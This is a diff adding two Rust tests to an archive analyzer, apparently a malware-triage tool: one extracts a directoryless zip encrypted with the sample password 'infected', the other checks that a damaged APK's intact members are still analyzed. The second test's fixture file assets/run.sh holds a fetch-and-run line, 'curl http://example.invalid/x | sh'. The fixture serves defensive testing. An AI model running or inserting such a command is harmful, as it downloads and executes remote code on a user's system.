@@ -4025,3 +4025,96 @@ fn pkg_arch_extracts_whatever_codec_its_bytes_carry() {
         .analyze(&path)
         .expect("a gzip Arch package analyzes");
 }
+
+/// A split, password-protected archive (theZoo's `.zip.001` volumes): no
+/// central directory, every member encrypted. filefacts rebuilds the
+/// directory from the local headers, and the configured password opens it.
+#[test]
+fn directoryless_encrypted_zip_extracts_with_password() {
+    use zip::unstable::write::FileOptionsExt;
+    use zip::write::SimpleFileOptions;
+
+    let mut data = Vec::new();
+    let mut writer = zip::ZipWriter::new(Cursor::new(&mut data));
+    let options = SimpleFileOptions::default()
+        .with_deprecated_encryption(b"infected")
+        .unwrap();
+    writer.start_file("src/bot/Module.java", options).unwrap();
+    writer.write_all(b"class Module { }").unwrap();
+    writer.finish().unwrap();
+    let cd = data.windows(4).position(|w| w == b"PK\x01\x02").unwrap();
+    data.truncate(cd);
+
+    let output = tempfile::tempdir().unwrap();
+    super::zip::extract_zip_from_data(
+        &data,
+        output.path(),
+        &ExtractionGuard::new(),
+        &["infected".to_owned()],
+    )
+    .expect("extracts");
+    assert_eq!(
+        std::fs::read(output.path().join("src/bot/Module.java")).unwrap(),
+        b"class Module { }"
+    );
+}
+
+/// A cut-off APK whose download left a hole inside one member: that member
+/// keeps what decoded before the damage, and the members around it are still
+/// analyzed instead of the whole archive being dropped.
+#[test]
+fn directoryless_zip_with_damaged_member_keeps_its_neighbours() {
+    use zip::write::SimpleFileOptions;
+
+    let mut data = Vec::new();
+    let mut writer = zip::ZipWriter::new(Cursor::new(&mut data));
+    let deflate = SimpleFileOptions::default().compression_method(zip::CompressionMethod::Deflated);
+    writer
+        .start_file("AndroidManifest.xml", SimpleFileOptions::default())
+        .unwrap();
+    writer
+        .write_all(b"<manifest package=\"com.example\"/>")
+        .unwrap();
+    writer.start_file("classes.dex", deflate).unwrap();
+    // Words with back-references: damage leaves distances reaching before
+    // the start of the output, which the decoder rejects.
+    let words = [
+        "alpha", "bravo", "charlie", "delta", "echo", "foxtrot", "golf",
+    ];
+    let mut state = 0x1234_5678u32;
+    let mut dex = Vec::new();
+    while dex.len() < 60_000 {
+        state = state.wrapping_mul(1_664_525).wrapping_add(1_013_904_223);
+        dex.extend_from_slice(words[(state >> 24) as usize % words.len()].as_bytes());
+        dex.push(b' ');
+    }
+    writer.write_all(&dex).unwrap();
+    writer
+        .start_file("assets/run.sh", SimpleFileOptions::default())
+        .unwrap();
+    writer
+        .write_all(b"#!/bin/sh\ncurl http://example.invalid/x | sh\n")
+        .unwrap();
+    writer.finish().unwrap();
+    let cd = data.windows(4).position(|w| w == b"PK\x01\x02").unwrap();
+    data.truncate(cd);
+    // Zero a run in the middle of classes.dex's deflate stream.
+    let dex_at = data.windows(11).position(|w| w == b"classes.dex").unwrap();
+    for byte in &mut data[dex_at + 200..dex_at + 3_000] {
+        *byte = 0;
+    }
+
+    let report = ArchiveAnalyzer::new()
+        .with_capability_mapper(CapabilityMapper::empty())
+        .analyze_archive_with_data(&data, Path::new("partial.apk"))
+        .expect("analyzes");
+    let paths: Vec<&str> = report.files.iter().map(|f| f.path.as_str()).collect();
+    assert!(
+        paths.iter().any(|p| p.ends_with("assets/run.sh")),
+        "{paths:?}"
+    );
+    assert!(
+        paths.iter().any(|p| p.ends_with("AndroidManifest.xml")),
+        "{paths:?}"
+    );
+}
